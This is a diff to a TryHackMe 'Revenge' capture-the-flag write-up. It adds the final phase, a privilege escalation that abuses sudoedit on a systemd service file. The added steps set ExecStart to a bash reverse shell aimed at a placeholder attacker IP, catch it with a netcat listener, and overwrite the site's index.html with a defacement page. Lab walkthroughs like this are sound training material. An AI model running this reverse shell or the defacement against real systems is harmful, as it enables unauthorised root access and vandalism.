@@ -1,8 +1,8 @@
 # Try Hack Me - Revenge
 # Author: Atharva Bordavekar
 # Difficulty: Medium
-# Points: 
-# Vulnerabilities: SQLi, Credential Theft, Hash cracking, Command injection in systemd service file
+# Points: 90
+# Vulnerabilities: SQLi, Credential Theft, Hash cracking, systemd service file abuse
 
 # Phase 1 - Reconnaissance:
 
@@ -87,6 +87,81 @@ sudo -l
 ```
 ![sudoprivileges]()
 
-i used AI to research about this type of privilege escalation and found out some key insights.
+i used AI to research about this type of privilege escalation and found out some key insights. 
 
-# TO BE CONTINUED TOMORROW 
+using sudoedit we can make changes to the systemd service file. a systemd service file defines how a background service (daemon) should start, stop, restart, and behave on a Linux system. now since we have the root level edit access over this service file, we can abuse it in such a way that we can get a reverse shell as root on our attacker machine.
+
+```bash
+# open the service file 
+sudoedit /etc/systemd/system/duckyinc.service
+```
+
+here as you can see changes are to be made only in the `User` and `ExecStart` placeholders. replace `flask-user` by `root` and replace the entire `ExecStart` value by `/bin/bash -c "bash -i >& /dev/tcp/<attacker_ip>/4444 0>&1"` . once this is done save the contents and close the editor.
+
+```bash
+#make systemd aware of the changes
+sudo systemctl daemon-reload
+```
+now just reload the systemd configurations to make systemd aware of the modified service file. after that we just restart the systemd service file to trigger the reverseshell. but before triggering the reverse shell just make sure to setup a netcat listener at port 4444.
+
+```bash
+nc -lnvp 4444
+```
+now systemd will run the ExecStart command as root because User=root was specified 
+
+```bash
+# trigger the reverse shell
+sudo systemctl restart duckyinc.service
+```
+
+and just like that we get a reverseshell as root. lets find the index.html file to deface it.
+
+```bash
+find / -name "index.html" 2>/dev/null
+```
+there are a lot of `index.html` files on the system but the relevant one is the one at `/var/www/duckyinc/templates/index.html`. lets quickly overwrite this file.
+
+```bash
+cat > /var/www/duckyinc/templates/index.html << 'EOF'
+<!DOCTYPE html>
+<html>
+<head>
+    <title>HACKED - Rubber Ducky Inc.</title>
+    <style>
+        body {
+            background: #000;
+            color: #0f0;
+            text-align: center;
+            font-family: monospace;
+            padding-top: 20%;
+            margin: 0;
+        }
+        h1 {
+            font-size: 72px;
+            text-shadow: 0 0 10px #0f0;
+        }
+        .flag {
+            margin-top: 50px;
+            font-size: 20px;
+            color: #ff0;
+        }
+    </style>
+</head>
+<body>
+    <h1>🔥 COMPROMISED 🔥</h1>
+    <p>Rubber Ducky Inc. has been successfully breached.</p>
+    <p>Billy sends his regards. Payment confirmed. 💰</p>
+    <div class="flag">THM rocks</div>
+</body>
+</html>
+EOF
+```
+
+![defaced]()
+
+now lets check the `/root` directory to grab the flag3.txt. 
+
+`NOTE: i guess we have to visit the website in the browser after defacing it to spawn the flag3.txt`
+
+and just like that, we have the final flag of this CTF!
+
